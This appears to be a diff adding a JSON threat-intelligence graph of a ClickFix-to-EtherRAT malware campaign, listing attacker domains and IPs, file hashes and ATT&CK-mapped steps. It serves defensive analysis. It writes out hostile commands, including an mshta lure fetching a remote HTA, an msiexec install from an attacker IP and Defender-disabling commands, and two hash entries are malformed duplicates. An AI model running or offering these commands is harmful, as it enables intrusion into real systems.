@@ -1,0 +1,918 @@
+{
+  "nodes": [
+    {
+      "id": "infra:cl.distritovagas.com",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "initial_access",
+        "domain_or_IP": "cl.distritovagas.com",
+        "is_compromised": "None",
+        "usage": "hosting"
+      }
+    },
+    {
+      "id": "infra:sonra.eutialyson.com",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "initial_access",
+        "domain_or_IP": "sonra.eutialyson.com",
+        "is_compromised": "false",
+        "usage": "hosting"
+      }
+    },
+    {
+      "id": "infra:anus-staylard.xyz",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "anus-staylard.xyz",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:pestrear-lamp.xyz",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "pestrear-lamp.xyz",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:uglyshop-mare.xyz",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "uglyshop-mare.xyz",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:rule-bead-dust.xyz",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "rule-bead-dust.xyz",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:fair-bath-fond.xyz",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "fair-bath-fond.xyz",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:resumeacceptable.com",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "resumeacceptable.com",
+        "is_compromised": "false",
+        "usage": "C2"
+      }
+    },
+    {
+      "id": "infra:77.110.122.58",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "77.110.122.58",
+        "is_compromised": "false",
+        "usage": "both"
+      }
+    },
+    {
+      "id": "infra:213.165.41.26",
+      "type": "Infrastructure",
+      "props": {
+        "attack_stage": "post_initial_access",
+        "domain_or_IP": "213.165.41.26",
+        "is_compromised": "None",
+        "usage": "C2"
+      }
+    },
+    {
+      "id": "hash:3b7ae925e2d64522b4f69b56285b05aeca8c5aab5ab46a9c02c4fafb69d881ce",
+      "type": "Hash",
+      "props": {
+        "cmdline": "",
+        "execution_form": "fileless",
+        "filepath": "",
+        "files": [
+          {
+            "filepath": "%TEMP%\\\u003crandom\u003e.tmp",
+            "is_masquerading": "None",
+            "role": "component"
+          }
+        ],
+        "hash": "3b7ae925e2d64522b4f69b56285b05aeca8c5aab5ab46a9c02c4fafb69d881ce",
+        "injected_processes": [
+          "chrome.exe",
+          "msedge.exe"
+        ],
+        "injection": "true"
+      }
+    },
+    {
+      "id": "hash:cd4e5e2c65b1660470d3446539ee68adf5faeece3eaeb46583623be9911ee145",
+      "type": "Hash",
+      "props": {
+        "cmdline": "",
+        "execution_form": "filebased",
+        "filepath": "%TEMP%\\\u003crandom\u003e.tmp",
+        "files": [],
+        "hash": "cd4e5e2c65b1660470d3446539ee68adf5faeece3eaeb46583623be9911ee145",
+        "injected_processes": [],
+        "injection": "false"
+      }
+    },
+    {
+      "id": "hash:2abe5dd3a057fdef935722e50e9251c272d29fd26113187b853a1f9a9cb89d9b",
+      "type": "Hash",
+      "props": {
+        "cmdline": "",
+        "execution_form": "filebased",
+        "filepath": "C:\\Users\\\u003cusername\u003e\\AppData\\Local\\Microsoft\\RunSearch\\RunSearch.exe",
+        "files": [
+          {
+            "filepath": "%LOCALAPPDATA%\\hyper-v.ver",
+            "is_masquerading": "true",
+            "role": "output"
+          },
+          {
+            "filepath": "%TEMP%\\dll_debug.log",
+            "is_masquerading": "false",
+            "role": "output"
+          }
+        ],
+        "hash": "2abe5dd3a057fdef935722e50e9251c272d29fd26113187b853a1f9a9cb89d9b",
+        "injected_processes": [],
+        "injection": "false"
+      }
+    },
+    {
+      "id": "hash:79f7b67ce8b39070f3e1c2b90fce0ce84134782a7dedcccc1edac197ee9e089b",
+      "type": "Hash",
+      "props": {
+        "cmdline": "msiexec /i \"%LocalAppData%\\inst24.msi\" /qn",
+        "execution_form": "filebased",
+        "filepath": "%LocalAppData%\\inst24.msi",
+        "files": [
+          {
+            "filepath": "C:\\Users\\\u003cusername\u003e\\AppData\\Local\\Microsoft\\RunSearch\\RunSearch.exe",
+            "is_masquerading": "true",
+            "role": "output"
+          }
+        ],
+        "hash": "79f7b67ce8b39070f3e1c2b90fce0ce84134782a7dedcccc1edac197ee9e089b",
+        "injected_processes": [],
+        "injection": "None"
+      }
+    },
+    {
+      "id": "hash:2ada24dd6e517f37942b749c2bd57ddd97445e9853002cee70a0bc30d0b0ce3a",
+      "type": "Hash",
+      "props": {
+        "cmdline": "msiexec /i http://77.110.122.58:23205/cons_1.0.1.msi /quiet /norestart",
+        "execution_form": "filebased",
+        "filepath": "",
+        "files": [
+          {
+            "filepath": "C:\\Users\\Administrator\\AppData\\Local\\FdgW2ni2h0it\\sq8whb\\node.exe",
+            "is_masquerading": "None",
+            "role": "output"
+          },
+          {
+            "filepath": "C:\\Users\\Administrator\\AppData\\Local\\FdgW2ni2h0it\\EkYqfsgfyz.ini",
+            "is_masquerading": "None",
+            "role": "output"
+          }
+        ],
+        "hash": "2ada24dd6e517f37942b749c2bd57ddd97445e9853002cee70a0bc30d0b0ce3a",
+        "injected_processes": [],
+        "injection": "None"
+      }
+    },
+    {
+      "id": "hash:2abe5dd3a057fdef935722e50e       9251c272d29fd26113187b853a1f9a9cb89d9b",
+      "type": "Hash",
+      "props": {
+        "cmdline": "",
+        "execution_form": "None",
+        "filepath": "",
+        "files": [],
+        "hash": "2abe5dd3a057fdef935722e50e       9251c272d29fd26113187b853a1f9a9cb89d9b",
+        "injected_processes": [],
+        "injection": "None"
+      }
+    },
+    {
+      "id": "hash:3b7ae925e2d64522b4f69b56285b0        5aeca8c5aab5ab46a9c02c4fafb69d881ce",
+      "type": "Hash",
+      "props": {
+        "cmdline": "",
+        "execution_form": "None",
+        "filepath": "",
+        "files": [],
+        "hash": "3b7ae925e2d64522b4f69b56285b0        5aeca8c5aab5ab46a9c02c4fafb69d881ce",
+        "injected_processes": [],
+        "injection": "None"
+      }
+    },
+    {
+      "id": "actor-1",
+      "type": "ThreatActor",
+      "props": {
+        "aliases": [],
+        "country": "",
+        "motivation": "financial_gain",
+        "name": "Unknown Actor (ClickFix/Potemkin)",
+        "transfers_access": "None"
+      }
+    },
+    {
+      "id": "playbook-1",
+      "type": "Playbook",
+      "props": {
+        "description": "A campaign starting with a ClickFix lure that deploys the Potemkin loader, RMMProject, and EtherRAT, followed by hands-on lateral movement across the network.",
+        "name": "ClickFix to EtherRAT Campaign"
+      }
+    },
+    {
+      "id": "step-1",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0002",
+          "tactic_name": "Execution",
+          "technique_id": "T1204",
+          "technique_name": "User Execution",
+          "subtechnique_id": "T1204.002",
+          "subtechnique_name": "Malicious File",
+          "procedure": "The user visited a compromised website and was instructed to run a ClickFix command in the Windows Run Dialog window: cmd /min /c \"pcalua.exe -a mshta.exe -c hxxps://cl.distritovagas.com/hte[.]hta\"\\1."
+        }
+      }
+    },
+    {
+      "id": "step-2",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0002",
+          "tactic_name": "Execution",
+          "technique_id": "T1059",
+          "technique_name": "Command and Scripting Interpreter",
+          "subtechnique_id": "T1059.003",
+          "subtechnique_name": "Windows Command Shell",
+          "procedure": "The HTA payload uses WScript.Shell to run curl silently downloading an MSI from sonra.eutialyson[.]com/inst24.msi, then executes it via msiexec /qn."
+        }
+      }
+    },
+    {
+      "id": "step-3",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0003",
+          "tactic_name": "Persistence",
+          "technique_id": "T1547",
+          "technique_name": "Boot or Logon Autostart Execution",
+          "subtechnique_id": "T1547.001",
+          "subtechnique_name": "Registry Run Keys / Startup Folder",
+          "procedure": "The MSI installer dropped the Potemkin loader to C:\\Users\\\u003cusername\u003e\\AppData\\Local\\Microsoft\\RunSearch\\RunSearch.exe and registered persistence via an MSI AutostartRegistry component creating HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\RunSearch."
+        }
+      }
+    },
+    {
+      "id": "step-4",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1568",
+          "technique_name": "Dynamic Resolution",
+          "subtechnique_id": "T1568.002",
+          "subtechnique_name": "Domain Generation Algorithms",
+          "procedure": "Potemkin uses a deterministic Domain Generation Algorithm (DGA) to generate 10,000 candidate domains and find its C2 server."
+        }
+      }
+    },
+    {
+      "id": "step-5",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0005",
+          "tactic_name": "Defense Evasion",
+          "technique_id": "T1620",
+          "technique_name": "Reflective Code Loading",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "Potemkin fetches the RMMProject DLL (avast_update.bin) from the C2 and reflectively loads it entirely in memory without calling LoadLibrary."
+        }
+      }
+    },
+    {
+      "id": "step-6",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0006",
+          "tactic_name": "Credential Access",
+          "technique_id": "T1555",
+          "technique_name": "Credentials from Password Stores",
+          "subtechnique_id": "T1555.003",
+          "subtechnique_name": "Credentials from Web Browsers",
+          "procedure": "RMMProject steals browser credentials and cookies. It bypasses Chrome App-Bound Encryption by dropping a helper DLL and injecting it into a spawned hidden browser process."
+        }
+      }
+    },
+    {
+      "id": "step-7",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1219",
+          "technique_name": "Remote Access Software",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "RMMProject establishes a remote terminal and screen control (RTSC) session by creating a hidden Windows desktop and launching a browser instance on it."
+        }
+      }
+    },
+    {
+      "id": "step-8",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0003",
+          "tactic_name": "Persistence",
+          "technique_id": "T1547",
+          "technique_name": "Boot or Logon Autostart Execution",
+          "subtechnique_id": "T1547.001",
+          "subtechnique_name": "Registry Run Keys / Startup Folder",
+          "procedure": "A second stage EtherRAT loader establishes persistence in the per-user Run key HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run under the value WindowsHost, executing conhost --headless with a Node.js runtime."
+        }
+      }
+    },
+    {
+      "id": "step-9",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1568",
+          "technique_name": "Dynamic Resolution",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "EtherRAT resolves its C2 address from the Ethereum blockchain (EtherHiding) by issuing eth_call requests across public RPC providers."
+        }
+      }
+    },
+    {
+      "id": "step-10",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1572",
+          "technique_name": "Protocol Tunneling",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "The threat actor deployed a Cloudflare tunnel (cloudflared renamed to svchost.exe) to expose a local service on 127.0.0.1:31024 to a public Cloudflare hostname."
+        }
+      }
+    },
+    {
+      "id": "step-11",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0007",
+          "tactic_name": "Discovery",
+          "technique_id": "T1033",
+          "technique_name": "System Owner/User Discovery",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "The attacker performed WMIExec recon against an endpoint using the command cmd.exe /Q /c whoami /groups | findstr /i admin."
+        }
+      }
+    },
+    {
+      "id": "step-12",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0008",
+          "tactic_name": "Lateral Movement",
+          "technique_id": "T1021",
+          "technique_name": "Remote Services",
+          "subtechnique_id": "T1021.006",
+          "subtechnique_name": "Windows Remote Management",
+          "procedure": "The activity shifted into hands-on-keyboard work over WinRM, logging a cmd shell created as DOMAIN\\Administrator on the target host."
+        }
+      }
+    },
+    {
+      "id": "step-13",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0005",
+          "tactic_name": "Defense Evasion",
+          "technique_id": "",
+          "technique_name": "Impair Defenses",
+          "subtechnique_id": "",
+          "subtechnique_name": "Disable or Modify Tools",
+          "procedure": "A PowerShell script patched AMSI in the current process by overwriting the amsiContext field and wrote Defender registry policies to neuter the engine."
+        }
+      }
+    },
+    {
+      "id": "step-14",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1572",
+          "technique_name": "Protocol Tunneling",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "The attacker pulled the Chisel binary and reflectively loaded it to establish a reverse SOCKS tunnel."
+        }
+      }
+    },
+    {
+      "id": "step-15",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0005",
+          "tactic_name": "Defense Evasion",
+          "technique_id": "",
+          "technique_name": "Impair Defenses",
+          "subtechnique_id": "",
+          "subtechnique_name": "Disable or Modify Tools",
+          "procedure": "The attacker succeeded in adding C:\\ProgramData\\p as a Defender exclusion path to create a persistent staging directory."
+        }
+      }
+    },
+    {
+      "id": "step-16",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0005",
+          "tactic_name": "Defense Evasion",
+          "technique_id": "",
+          "technique_name": "Impair Defenses",
+          "subtechnique_id": "",
+          "subtechnique_name": "Disable or Modify Tools",
+          "procedure": "The attacker stopped the Defender service outright using Stop-Service WinDefend -Force and sc.exe commands."
+        }
+      }
+    },
+    {
+      "id": "step-17",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0007",
+          "tactic_name": "Discovery",
+          "technique_id": "T1518",
+          "technique_name": "Software Discovery",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "The operator ran additional reconnaissance looking for ScreenConnect or ConnectWise installations using Get-WmiObject Win32_Product."
+        }
+      }
+    },
+    {
+      "id": "step-18",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0003",
+          "tactic_name": "Persistence",
+          "technique_id": "T1053",
+          "technique_name": "Scheduled Task/Job",
+          "subtechnique_id": "T1053.005",
+          "subtechnique_name": "Scheduled Task",
+          "procedure": "The attacker created a scheduled task named msiInstall2 to retrieve and execute the EtherRAT MSI installer."
+        }
+      }
+    },
+    {
+      "id": "step-19",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0011",
+          "tactic_name": "Command and Control",
+          "technique_id": "T1571",
+          "technique_name": "Non-Standard Port",
+          "subtechnique_id": "",
+          "subtechnique_name": "",
+          "procedure": "Established a second scheduled task named ekShell2 pointing at a PowerShell reverse shell script that opened a TCP connection to 77.110.122.58:43301."
+        }
+      }
+    },
+    {
+      "id": "step-20",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0005",
+          "tactic_name": "Defense Evasion",
+          "technique_id": "",
+          "technique_name": "Impair Defenses",
+          "subtechnique_id": "",
+          "subtechnique_name": "Disable or Modify Tools",
+          "procedure": "The attacker ran ek_kill_av.ps1 and ek_full.ps1 to comprehensively disable Defender via registry policies, Set-MpPreference toggles, and direct service kills."
+        }
+      }
+    },
+    {
+      "id": "step-21",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0008",
+          "tactic_name": "Lateral Movement",
+          "technique_id": "T1021",
+          "technique_name": "Remote Services",
+          "subtechnique_id": "T1021.002",
+          "subtechnique_name": "SMB/Windows Admin Shares",
+          "procedure": "The attacker reached the domain controller over WMIExec, dropping encoded PowerShell loaders."
+        }
+      }
+    },
+    {
+      "id": "step-22",
+      "type": "Step",
+      "props": {
+        "ttp": {
+          "tactic_id": "TA0008",
+          "tactic_name": "Lateral Movement",
+          "technique_id": "T1021",
+          "technique_name": "Remote Services",
+          "subtechnique_id": "T1021.002",
+          "subtechnique_name": "SMB/Windows Admin Shares",
+          "procedure": "The attacker shifted into bulk lateral movement via SMBExec, echoing commands into batch files to push the MSI installer across the network."
+        }
+      }
+    }
+  ],
+  "edges": [
+    {
+      "from": "hash:3b7ae925e2d64522b4f69b56285b05aeca8c5aab5ab46a9c02c4fafb69d881ce",
+      "to": "infra:anus-staylard.xyz",
+      "rel": "CONTACTS"
+    },
+    {
+      "from": "hash:2abe5dd3a057fdef935722e50e9251c272d29fd26113187b853a1f9a9cb89d9b",
+      "to": "infra:anus-staylard.xyz",
+      "rel": "CONTACTS"
+    },
+    {
+      "from": "hash:79f7b67ce8b39070f3e1c2b90fce0ce84134782a7dedcccc1edac197ee9e089b",
+      "to": "infra:sonra.eutialyson.com",
+      "rel": "CONTACTS"
+    },
+    {
+      "from": "hash:2ada24dd6e517f37942b749c2bd57ddd97445e9853002cee70a0bc30d0b0ce3a",
+      "to": "infra:77.110.122.58",
+      "rel": "CONTACTS"
+    },
+    {
+      "from": "actor-1",
+      "to": "playbook-1",
+      "rel": "HAS_PLAYBOOK"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-1",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-1",
+      "to": "step-2",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-1",
+      "to": "infra:cl.distritovagas.com",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-2",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-2",
+      "to": "step-3",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-2",
+      "to": "infra:sonra.eutialyson.com",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-2",
+      "to": "hash:79f7b67ce8b39070f3e1c2b90fce0ce84134782a7dedcccc1edac197ee9e089b",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-3",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-3",
+      "to": "step-4",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-3",
+      "to": "hash:2abe5dd3a057fdef935722e50e9251c272d29fd26113187b853a1f9a9cb89d9b",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-4",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-4",
+      "to": "step-5",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-4",
+      "to": "infra:anus-staylard.xyz",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-4",
+      "to": "infra:pestrear-lamp.xyz",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-4",
+      "to": "infra:uglyshop-mare.xyz",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-4",
+      "to": "infra:rule-bead-dust.xyz",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-4",
+      "to": "infra:fair-bath-fond.xyz",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-5",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-5",
+      "to": "step-6",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-5",
+      "to": "hash:3b7ae925e2d64522b4f69b56285b05aeca8c5aab5ab46a9c02c4fafb69d881ce",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-6",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-6",
+      "to": "step-7",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-6",
+      "to": "hash:cd4e5e2c65b1660470d3446539ee68adf5faeece3eaeb46583623be9911ee145",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-7",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-7",
+      "to": "step-8",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-8",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-8",
+      "to": "step-9",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-9",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-9",
+      "to": "step-10",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-9",
+      "to": "infra:resumeacceptable.com",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-10",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-10",
+      "to": "step-11",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-11",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-11",
+      "to": "step-12",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-12",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-12",
+      "to": "step-13",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-13",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-13",
+      "to": "step-14",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-14",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-14",
+      "to": "step-15",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-14",
+      "to": "infra:77.110.122.58",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-14",
+      "to": "infra:213.165.41.26",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-15",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-15",
+      "to": "step-16",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-16",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-16",
+      "to": "step-17",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-17",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-17",
+      "to": "step-18",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-18",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-18",
+      "to": "step-19",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-18",
+      "to": "infra:77.110.122.58",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "step-18",
+      "to": "hash:2ada24dd6e517f37942b749c2bd57ddd97445e9853002cee70a0bc30d0b0ce3a",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-19",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-19",
+      "to": "step-20",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-19",
+      "to": "infra:77.110.122.58",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-20",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-20",
+      "to": "step-21",
+      "rel": "NEXT"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-21",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-21",
+      "to": "step-22",
+      "rel": "NEXT"
+    },
+    {
+      "from": "step-21",
+      "to": "infra:77.110.122.58",
+      "rel": "INVOLVES"
+    },
+    {
+      "from": "playbook-1",
+      "to": "step-22",
+      "rel": "HAS_STEP"
+    },
+    {
+      "from": "step-22",
+      "to": "infra:77.110.122.58",
+      "rel": "INVOLVES"
+    }
+  ]
+}
